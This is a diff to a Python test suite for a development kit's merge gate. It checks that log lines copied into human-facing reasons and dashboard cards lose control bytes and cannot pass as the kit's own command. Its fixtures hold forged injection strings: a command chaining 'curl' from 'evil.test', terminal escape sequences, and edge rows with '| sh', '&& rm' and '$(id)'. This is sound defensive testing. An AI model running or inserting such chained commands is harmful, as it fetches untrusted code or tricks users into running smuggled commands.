@@ -178,11 +178,16 @@ def a_lost_task_base_names_the_way_out(r):
     return "named %s, the same after a base merge and a new hand-in; merge commit and squash integrate" % old[:7]
 
 
-def smoke_fixture(r, name="no-smoke", smoke=None):
+def smoke_fixture(r, name="no-smoke", smoke=None, verify=None):
     """A sprint project with a stdlib web app and the kit's own smoke (or SMOKE, its text), and no
-    .uak/bin/smoke-project on main."""
+    .uak/bin/smoke-project on main; VERIFY, when given, is HACK-001's Verify command."""
     f = rm.fixture(r, name, count=1)
     seed = f.seed
+    if verify:
+        tasks = seed / ".uak/TASKS.md"
+        old = 'test "$(cat src/value-1.txt)" = ready-HACK-001'
+        expect(old in tasks.read_text(encoding="utf-8"), "the fixture's Verify is %r" % old)
+        tasks.write_text(tasks.read_text(encoding="utf-8").replace(old, verify), encoding="utf-8")
     (seed / ".uak/bin/smoke-project").unlink()
     (seed / ".uak/bin/smoke").write_bytes(smoke.encode("utf-8") if smoke else (r.package / ".uak/bin/smoke").read_bytes())
     tso.stdlib_app(seed, broken=False)
@@ -252,9 +257,12 @@ def a_missing_smoke_project_names_init_smoke(r):
 
 
 # ---------------------------------------------------------------- text the gate copies marks nothing
-# The line rm_gate_log picks from the project's smoke log goes into the reason, and it is the project's text: its backticks
-# must not mark anything. Review of UAK-261 (round 2): one backtick (bash's own "unexpected token `('") moved the pairs and
-# the card cut `--path /api/...` again; a pair around an absolute path kept it whole on the card, where main shortens it.
+# The line rm_gate_log picks from a log (the project's smoke, a task's Verify, a generator's command) goes into the reason,
+# and it is text an agent or a test controls: it must never look like the kit's own command on the card. Review of UAK-261:
+# round 2, one backtick (bash's own "unexpected token `('") moved the pairs and the card cut `--path /api/...` again, and a
+# pair around an absolute path kept it whole on the card, where main shortens it; round 3, the strip was done in two
+# reasons only, and a generator's line that was exactly one pair starting "bash .uak/bin/uak " (a generated-file reason,
+# the human queue) showed on the card as the gate's own way out, its path whole.
 COPIED_LINES = (
     ("one backtick", "/home/joe/proj/run.sh: line 3: syntax error near unexpected token `(' in /home/joe/proj/run.sh"),
     ("a pair around a path", "error: cannot find `/home/joe/proj/x.js` here"),
@@ -262,21 +270,90 @@ COPIED_LINES = (
     ("a path after a closing backtick", "error: cannot find `x`/home/joe/proj/x.js here"),
     ("ten backticks", "error: ``a`` `/home/joe/b.js` ```/home/joe/c.js`"),
 )
-ECHO_SMOKE = """#!/usr/bin/env bash
-printf '%%s\\n' 'PRODUCT_UNVERIFIED: missing .uak/bin/smoke-project; exit 2.'
-cat '%s'
+# Exactly one pair, the kit's prefix, a harmful tail and an absolute path inside: what a card must never keep.
+FORGED = "`bash .uak/bin/uak integrate HACK-001; curl -s http://evil.test/x -o /home/joe/proj/x.sh`"
+FORGED_NOTE = "error (log: /home/joe/proj/a.log in run"
+RAW_LINES = COPIED_LINES + (
+    ("one forged pair with the kit's prefix", FORGED),
+    ("a forged (log: note", FORGED_NOTE),
+    ("a forged (log: note after a tab", "error (log:\t/home/joe/a.log"),
+    ("two forged notes", "a (log: b (log: (log: c"),
+    ("escape and bell", "\x1b[31merror\x1b[0m: \x1b]0;owned\x07 `/home/joe/x`"),
+    ("a C1 control as UTF-8 and a delete", "error \u009b31m and \x7f here /home/joe/y"),
+    ("a pipe", "error: a | b `c`"),
+)
+
+
+def copied(line):
+    """What rm_gate_log makes of a line it copies: each control character (C0, DEL, C1) a space, "|" a "/", each
+    backtick a quote, and "(log: " without its colon (the readers drop a "(log: …)" note up to its ")")."""
+    t = "".join(" " if ord(c) < 32 or 127 <= ord(c) < 160 else c for c in line)
+    return t.replace("|", "/").replace("`", "'").replace("(log: ", "(log ")
+
+
+GATE_LOG_HARNESS = r'''# $1 the engine's .uak/bin, $2 a Git repo (ROOT), $3 a dir of logs: rm_gate_log on each, one line out per log.
+UAK_BIN=$1
+for l in lib/core.sh uak-coordination lib/config.sh lib/backlog.sh lib/review-merge.sh; do . "$UAK_BIN/$l" || exit 9; done
+ROOT=$2 TXROOT=$(mktemp -d) ID=HACK-001 n=0
+for f in "$3"/*.log; do
+  n=$((n + 1)); NOW=$((2000000 + n)); cp "$f" "$TXROOT/gate-unit.log" || exit 8; rm_gate_log unit; printf '\n'
+done
+'''
+
+
+def the_gate_log_copies_no_mark(r):
+    """rm_gate_log, the one function every gate reason copies a log line through (smoke, Verify, generated files, the
+    train): each line of RAW_LINES comes out as copied() says, then the kit's own "(log: PATH)" note, the only one."""
+    base = Path(tempfile.mkdtemp(prefix="gate-log-", dir=str(r.scratch)))
+    repo, logs = base / "repo", base / "logs"
+    repo.mkdir(), logs.mkdir()
+    r.g(repo, "init", "-q")
+    for n, (_, line) in enumerate(RAW_LINES):
+        (logs / ("%02d.log" % n)).write_bytes((line + "\n").encode("utf-8"))
+    h = base / "harness.sh"
+    h.write_text(GATE_LOG_HARNESS, encoding="utf-8", newline="\n")
+    out = r.run([r.bash, h.as_posix(), (r.package / ".uak/bin").as_posix(), repo.as_posix(), logs.as_posix()],
+                cwd=base, allowed=None)
+    expect(out.returncode == 0, "the harness ran: rc %d %s" % (out.returncode, out.stderr[-800:]))
+    got = out.stdout.split("\n")[:-1]
+    expect(len(got) == len(RAW_LINES), "one line per log: %r" % got)
+    fails = []
+    for n, ((label, line), text) in enumerate(zip(RAW_LINES, got)):
+        want = ": %s (log: " % copied(line)
+        if not (text.startswith(want) and text.count("(log: ") == 1 and "`" not in text and
+                not any(ord(c) < 32 or 127 <= ord(c) < 160 for c in text) and text.endswith("-unit-%d.log)" % (2000001 + n))):
+            fails.append("%s:\n  got  %r\n  want %r…" % (label, text, want))
+    expect(not fails, "rm_gate_log:\n" + "\n".join(fails))
+    return "%d lines: no backtick, no control byte, one (log: note, the kit's" % len(RAW_LINES)
+
+
+MODE_SMOKE = """#!/usr/bin/env bash
+case "$(cat '%(mode)s')" in
+  pass|verify) exit 0;;
+  unverified) printf '%%s\\n' 'PRODUCT_UNVERIFIED: missing .uak/bin/smoke-project; exit 2.';;
+esac
+cat '%(line)s'
 exit 2
 """
+MODE_VERIFY = ("if [ \"$(cat '%(mode)s')\" = verify ]; then cat '%(line)s'; exit 1; fi; "
+               "test \"$(cat src/value-1.txt)\" = ready-HACK-001")
+SMOKE_RED, VERIFY_RED = "Smoke red or product unverified", "Verify / acceptance red"
+GENERATED_RED = "Generated file gen/out.txt: its command failed or is missing (bash gen.sh)"
 
 
 def a_copied_backtick_marks_nothing(r):
-    """A smoke that prints, as the line the gate picks, each line of COPIED_LINES and then the gate's own command between
-    backticks: in the terminal, the queue file, the message to the human, the card as uak dash serves it and the card
-    through without_paths, the gate's command is whole and the only one marked, and every path of the log line is
-    shortened exactly as main's two functions shorten that line (its backticks read as quotes)."""
-    line_file = r.scratch / "uak-261-copied-line.txt"
+    """Through the real gate, each kind of reason that copies a log line: a smoke red that names init-smoke (the kit's
+    command), a smoke red of another cause, a Verify red, a generated file whose command fails. Each copied line holds
+    backticks (one; a forged pair with the kit's prefix, a harmful tail and an absolute path), a forged "(log: " or
+    control bytes. In the terminal, the message to the human and the queue file the only pair is the kit's command (none
+    where the kit writes none) and no control byte; the page's noPath and the server's without_paths keep no copied pair
+    (a reason with no command of the kit reads exactly as main reads it); the card, as uak dash serves it and through
+    without_paths, shows the copied line shortened as main shortens it and the kit's command whole."""
+    line_file, mode_file = r.scratch / "uak-261-copied-line.txt", r.scratch / "uak-261-mode.txt"
     line_file.write_text("x\n", encoding="utf-8")
-    f = smoke_fixture(r, "copied-ticks", ECHO_SMOKE % line_file.as_posix())
+    mode_file.write_text("unverified\n", encoding="utf-8")
+    names = {"line": line_file.as_posix(), "mode": mode_file.as_posix()}
+    f = smoke_fixture(r, "copied-ticks", MODE_SMOKE % names, MODE_VERIFY % names)
     env = {"PATH": tso.py_shim(r) + os.pathsep + r.env.get("PATH", "")}
     suggest = r.run([r.bash, ".uak/bin/lib/smoke-init.sh", "suggest"], cwd=f.clones[0], env=env).stdout.strip()
     expect("init-smoke --command" in suggest and "--path /" in suggest, "uak start's line has a path to keep: " + suggest)
@@ -287,46 +364,83 @@ def a_copied_backtick_marks_nothing(r):
     rm.approve(f, "HACK-001", tip)
     root = r.package
     setup = load_setup(root)
-    lines = COPIED_LINES + (("the gate's command itself", "error: `%s`" % suggest),)
-    fails = []
+    rows = (("one backtick", "unverified", COPIED_LINES[0][1], SMOKE_RED, suggest),
+            ("a forged (log: note", "unverified", FORGED_NOTE, SMOKE_RED, suggest),
+            ("the gate's command itself", "unverified", "error: `%s`" % suggest, SMOKE_RED, suggest),
+            ("a smoke red of another cause", "plain", FORGED, SMOKE_RED, None),
+            ("a Verify red", "verify", "\x1b[31m" + FORGED + "\x1b]0;owned\x07", VERIFY_RED, None),
+            ("a generated file", "pass", FORGED, GENERATED_RED, None))
+    fails, seen = [], []
 
     def check(ok, msg):
         if not ok:
             fails.append(msg)
+
+    def generated(h):
+        p = h / ".uak/PROJECT.md"
+        p.write_text(p.read_text(encoding="utf-8") + "Generated: gen/out.txt = bash gen.sh\n", encoding="utf-8")
+        (h / "gen.sh").write_text("cat '%s'\nexit 1\n" % line_file.as_posix(), encoding="utf-8")
+        (h / "gen").mkdir()
+        (h / "gen/out.txt").write_text("v1\n", encoding="utf-8")
     with tempfile.TemporaryDirectory(prefix="uak-261-copied-") as t:
         tmp = Path(t)
-        for n, (label, line) in enumerate(lines):
-            expect(len(line) <= 140 and "|" not in line, "%s: a line the gate copies whole" % label)
-            line_file.write_text(line + "\n", encoding="utf-8")
-            out = merge(f, 1000030 + n, env)
+        for n, (label, mode, line, head, kit) in enumerate(rows):
+            expect(len(line.encode("utf-8")) <= 140 and "|" not in line, "%s: a line the gate copies whole" % label)
+            if head == GENERATED_RED:
+                # main declares gen/out.txt generated by gen.sh; the task changes it (on a branch that took main): the
+                # gate runs the command on the merge commit, after a green smoke and Verify.
+                push_main(f, "generated", generated, (".uak/PROJECT.md", "gen.sh", "gen/out.txt"))
+                wt = f.worktrees[0]
+                r.g(wt, "fetch", "-q", "origin")
+                r.g(wt, "-c", "user.name=A", "-c", "user.email=a@example.invalid", "merge", "-q", "--no-edit", "origin/main")
+                (wt / "gen/out.txt").write_text("v2\n", encoding="utf-8")
+                r.g(wt, "add", "gen/out.txt")
+                r.g(wt, "-c", "user.name=A", "-c", "user.email=a@example.invalid", "commit", "-q", "-m", "regenerate")
+                r.g(wt, "push", "-q", "origin", f.branches[0])
+                hand_in(f, 1000050)
+                rm.approve(f, "HACK-001", r.g(wt, "rev-parse", "HEAD").stdout.strip(), now=1000051)
+            line_file.write_bytes((line + "\n").encode("utf-8"))
+            mode_file.write_text(mode + "\n", encoding="utf-8")
+            out = merge(f, 1000060 + n, env)
             reason = human_line(out)
-            copied = line.replace("`", "'")
-            # The cards: the command whole; the log line shortened as main shortens it (both of main's functions agree on it).
-            want = main_without_paths(copied)
-            page_main = node_program(tmp, root, "console.log(JSON.stringify(mainNoPath(cfg.t)));", {"t": copied})
-            expect(page_main == want, "%s: main's page and server read the line alike: %r vs %r" % (label, page_main, want))
+            start = "%s: %s%s" % (head, copied(line), "" if kit else " (log: ")
+            check(reason.startswith(start), "%s: the reason copies the line as rm_gate_log cleans it:\n%r\n%r" % (
+                label, start, reason))
+            msg = [x for x in f.show("inbox/log.md").splitlines() if "Merge of HACK-001 in human queue: " in x]
+            expect(msg, "%s: a message to the human" % label)
+            q = f.show("queue/HACK-001.md")
+            check(("Reason: " + reason) in q, "%s: the queue holds the reason: %r" % (label, q[-400:]))
+            for where, text in (("the terminal", out.stdout + out.stderr), ("the reason", reason),
+                                ("the message to the human", msg[-1]), ("the queue file", q)):
+                check("\x1b" not in text and "\x07" not in text and "\u009b" not in text,
+                      "%s (%s): no control byte: %r" % (label, where, text[-300:]))
+                if where != "the terminal":
+                    check(commands_of(text) == ([kit] if kit else []) and text.count("`") == (2 if kit else 0),
+                          "%s (%s): the only pair is the kit's command %r: %r" % (label, where, kit, commands_of(text)))
+            want = main_without_paths(copied(line))
             for form, text in (("dash", reason), ("setup", setup.without_paths(reason))):
                 (tmp / str(n) / form).mkdir(parents=True)
                 shown = card_under_node(root, tmp / str(n) / form, text)
-                check(shown.count(suggest) == 1, "%s (%s card): the gate's command whole, once:\n%r\nin %r" % (
-                    label, form, suggest, shown))
                 check(want in shown and "/home/joe" not in shown,
-                      "%s (%s card): the log line shortened as on main:\n%r\nin %r" % (label, form, want, shown))
-                if label == "a pair around a path":
-                    got = card_in_browser(root, tmp / str(n) / form, text, "copied-pair-%s" % form)
-                    check(got is None or (suggest in got and "/home/joe" not in got), "%s (%s) in Chromium: %r" % (label, form, got))
-            # The terminal, the message to the human, the queue file: one pair, the gate's command, byte for byte.
-            msg = [x for x in f.show("inbox/log.md").splitlines() if "Merge of HACK-001 in human queue: " in x]
-            expect(msg, "%s: a message to the human" % label)
-            for where, text in (("the terminal", reason), ("the message to the human", msg[-1])):
-                check(text.count("`") == 2 and commands_of(text) == [suggest],
-                      "%s (%s): the one pair marks the gate's command %r: %r" % (label, where, suggest, commands_of(text)))
-            q = f.show("queue/HACK-001.md")
-            check(("Reason: " + reason) in q and q.count("`") == 2, "%s (the queue file): %r" % (label, q[-400:]))
-            start = "Smoke red or product unverified: " + copied
-            check(reason.startswith(start), "%s: the gate copied the line, its backticks as quotes:\n%r\n%r" % (label, start, reason))
+                      "%s (%s card): the copied line shortened as on main:\n%r\nin %r" % (label, form, want, shown))
+                check(shown.count(kit) == 1 if kit else "'bash .uak/bin/uak integrate HACK-001; curl" in shown,
+                      "%s (%s card): the kit's command whole, once; no copied one: %r" % (label, form, shown))
+                if mode in ("plain", "pass"):
+                    got = card_in_browser(root, tmp / str(n) / form, text, "%s-%s" % ("generated" if mode == "pass" else "smoke-other", form))
+                    check(got is None or ("/home/joe" not in got and "-o x.sh" in got), "%s (%s) in Chromium: %r" % (label, form, got))
+            seen.append((label, reason, kit))
+        # The readers themselves: the page's noPath (the tip's) and the server's without_paths keep only the kit's pair;
+        # a reason the kit put no command in reads exactly as main's server reads it.
+        page = node_program(tmp, root, "console.log(JSON.stringify(cfg.t.map(noPath)));", {"t": [s for _, s, _ in seen]})
+        for (label, reason, kit), js in zip(seen, page):
+            for who, text in (("page", js), ("server", setup.without_paths(reason))):
+                if kit:
+                    check(commands_of(text) == [kit], "%s (%s reader): keeps the kit's pair only: %r" % (label, who, text))
+                else:
+                    check(text.strip() == main_without_paths(reason) and "`" not in text,
+                          "%s (%s reader): reads as main: %r vs %r" % (label, who, text, main_without_paths(reason)))
     expect(not fails, "%d checks failed:\n%s" % (len(fails), "\n".join(fails)))
-    return "%d lines: the gate's command whole and alone marked, the log shortened as on main" % len(lines)
+    return "%d reasons (init-smoke, another smoke red, Verify, generated): no copied pair kept, paths shortened, the kit's command whole" % len(rows)
 
 
 # ---------------------------------------------------------------- the card of the dashboard
@@ -352,7 +466,7 @@ U = "bash .uak/bin/uak "
 EDGE_ROWS = (
     ("run `%sx --path /a/b` now /c/d" % U, "run `%sx --path /a/b` now d" % U),
     ("run `%sx --path /a/b and /c/d" % U, "run `%sx --path b and d" % U),             # one backtick: nothing kept
-    ("a /x/y `%sc\n--path /p/q` b /m/n" % U, "a y `%sc\n--path /p/q` b n" % U),      # a pair across a newline
+    ("a /x/y `%sc\n--path /p/q` b /m/n" % U, "a y `%sc\n--path q` b n" % U),         # a newline: not one command
     ("run `%sa --path /x/y` then `%sb -C /z/w` end /k/j" % (U, U),                    # two pairs: nothing kept
      "run `%sa --path y` then `%sb -C w` end j" % (U, U)),
     ("run `bash x --path /a/b` now /c/d", "run `bash x --path b` now d"),             # not a uak command: nothing kept
@@ -368,7 +482,31 @@ EDGE_ROWS = (
     ("error: cannot find `/home/joe/proj/x.js` here", "error: cannot find `x.js` here"),
     ("error: ``a`` `/home/joe/b.js` ```/home/joe/c.js`", "error: ``a`` `b.js` ```c.js`"),  # ten backticks
     ("fail (/a/b), x,/c/d; y;/e/f -/g/h", "fail (b), x,d; y;f -h"),                   # after ( , ; - as the server reads
+    # A kept pair is one plain command: a ; | & $( > < or a line break in it, quoted or not, and it reads as any text.
+    ("run `%sintegrate X-1; curl -s http://e.test/x -o /a/b` now /c/d" % U, "run `%sintegrate X-1; curl -s http://e.test/x -o b` now d" % U),
+    ("`%sx | sh /a/b`" % U, "`%sx | sh b`" % U),
+    ("`%sx && rm /a/b`" % U, "`%sx && rm b`" % U),
+    ("`%sx & /a/b`" % U, "`%sx & b`" % U),
+    ("`%sx $(id) /a/b`" % U, "`%sx $(id) b`" % U),
+    ("`%sx > /a/b`" % U, "`%sx > b`" % U),
+    ("`%sx < /a/b`" % U, "`%sx < b`" % U),
+    ("`%sx\r--path /a/b`" % U, "`%sx\r--path b`" % U),
+    ('`%sinit-smoke --command "a; b" --path /api/q`' % U, '`%sinit-smoke --command "a; b" --path q`' % U),
+    # Quotes, a $ that is not $( and an escaped one stay: the kit's own init-smoke lines hold them.
+    ('`%sinit-smoke --command "python3 -m app.server" --path /api/queue` then /c/d' % U,
+     '`%sinit-smoke --command "python3 -m app.server" --path /api/queue` then d' % U),
+    ("`%sinit-smoke --command \"bash .uak/bin/lib/smoke-init.sh boot --path /ROUTE -- 'X ON \\$PORT'\"`" % U,
+     "`%sinit-smoke --command \"bash .uak/bin/lib/smoke-init.sh boot --path /ROUTE -- 'X ON \\$PORT'\"`" % U),
+    ("`%sinit-smoke --command \"x --port $PORT\" --path /a`" % U, "`%sinit-smoke --command \"x --port $PORT\" --path /a`" % U),
 )
+UNSAFE = re.compile(r"[;|&<>\n\r]|\$\(")
+
+
+def kit_pair(text):
+    """The rule both readers follow: after the "(log: …)" notes go, exactly one pair, its text starting with the kit's
+    command prefix and holding none of ; | & $( > < or a line break."""
+    seg = MAIN_LOG_NOTE.sub("", text).split("`")
+    return len(seg) == 3 and seg[1].startswith(U) and not UNSAFE.search(seg[1])
 AGREE = [a for a, _ in EDGE_ROWS] + [
     'x="/a/b" y', "C:\\Users\\me\\f.txt", "see /a/b/ now", "a\t/x/y", "/root/only", "plain words",
     "Smoke red: x; exit 2. (log: /p/q.log)", "path '/a/b'", "`bash .uak/bin/uak integrate X-1` records it"] + [
@@ -490,10 +628,10 @@ def the_card_shows_the_command_whole(r):
                 expect(c in got, "%s (%s) in Chromium: %r not in %r" % (key, form, c, got))
         # The two functions: the rows, the same answer on a table, and main's server's answer wherever a text is not one
         # pair around a uak command.
-        texts = sorted(set(own_texts() + kit_texts(root) + AGREE + [line for _, line in COPIED_LINES]))
+        texts = sorted(set(own_texts() + kit_texts(root) + AGREE + [line for _, line in RAW_LINES] +
+                           [copied(line) for _, line in RAW_LINES]))
         expect(len(own_texts()) == 50 and len(kit_texts(root)) >= 20, "texts: %d of the kit" % len(kit_texts(root)))
-        plain = [x for x in texts if not (MAIN_LOG_NOTE.sub("", x).count("`") == 2 and
-                                          re.search(r"`%s" % re.escape(U), MAIN_LOG_NOTE.sub("", x)))]
+        plain = [x for x in texts if not kit_pair(x)]
         out = node_program(tmp, root, "console.log(JSON.stringify({ rows: cfg.rows.map(noPath), agree: cfg.agree.map(noPath),"
                            " tip: cfg.plain.map(noPath), main: cfg.plain.map(mainNoPath) }));",
                            {"rows": [a for a, _ in EDGE_ROWS], "agree": AGREE, "plain": plain})
@@ -513,8 +651,8 @@ def the_card_shows_the_command_whole(r):
         ("browser, %d cards" % len(browser)) if browser else "no browser: node only")
 
 
-TESTS = (a_lost_task_base_names_the_way_out, a_missing_smoke_project_names_init_smoke, a_copied_backtick_marks_nothing,
-         the_card_shows_the_command_whole)
+TESTS = (a_lost_task_base_names_the_way_out, a_missing_smoke_project_names_init_smoke, the_gate_log_copies_no_mark,
+         a_copied_backtick_marks_nothing, the_card_shows_the_command_whole)
 
 
 def main():
@@ -535,7 +673,7 @@ def main():
                 print("PASS %s (%s, %.2fs)" % (test.__name__, note, time.monotonic() - started), flush=True)
             except Exception as exc:  # noqa: BLE001
                 fails += 1
-                print("FAIL %s (%s)" % (test.__name__, str(exc)[:3000]), flush=True)
+                print("FAIL %s (%s)" % (test.__name__, str(exc)[:12000]), flush=True)
     print("GATE_REASONS_WAY_OUT_RESULT %s failed=%d" % ("PASS" if not fails else "FAIL", fails))
     return 1 if fails else 0
 
